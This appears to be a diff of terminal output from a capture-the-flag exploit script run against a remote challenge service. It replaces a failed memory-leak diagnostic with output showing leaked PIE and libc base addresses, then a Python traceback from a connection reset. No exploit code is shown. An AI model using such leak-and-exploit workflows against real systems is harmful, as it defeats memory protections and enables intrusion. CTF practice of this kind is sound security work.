@@ -1,8 +1,19 @@
 % DEBUG=1 python3 main.py 136.71.32.116 6026 2>&1 | head -20
-[dbg] contact/0 fwd[:16]= back_nz=0
-[dbg] contact/1 fwd[:16]= back_nz=0
-[dbg] contact/3 fwd[:16]= back_nz=0
-[!] leak failed. diag: LINK seen=0 NODE seen=False nonzero reads=0/184
-    -> in-bounds reads returned no 'NODE' magic: the audit
-       (process_vm_readv) read primitive is not returning data
-       in this environment, or the stream is desynced.
+[dbg] contact/0 win[:16]=00000000000000000000000000000000 nz=107
+[*] pie  = 0x7e88d7d12000
+[*] libc = 0x7e88d7add000
+[*] aligned (commitSize=0x21000) -> packet @ 0x7e88d7d1e000
+Traceback (most recent call last):
+  File "/Users/kota_n/develop/ctf/backdoorctf-2026/waypoint/main.py", line 199, in <module>
+    main()
+    ~~~~^^
+  File "/Users/kota_n/develop/ctf/backdoorctf-2026/waypoint/main.py", line 177, in main
+    sys.stdout.write(t.recv_until(b"DONE", 3.0).decode("latin1", "replace"))
+                     ~~~~~~~~~~~~^^^^^^^^^^^^^^
+  File "/Users/kota_n/develop/ctf/backdoorctf-2026/waypoint/main.py", line 59, in recv_until
+    self._fill(0.3)
+    ~~~~~~~~~~^^^^^
+  File "/Users/kota_n/develop/ctf/backdoorctf-2026/waypoint/main.py", line 43, in _fill
+    c = self.sock.recv(65536) if self.sock else os.read(self._fd(), 65536)
+        ~~~~~~~~~~~~~~^^^^^^^
+ConnectionResetError: [Errno 54] Connection reset by peer
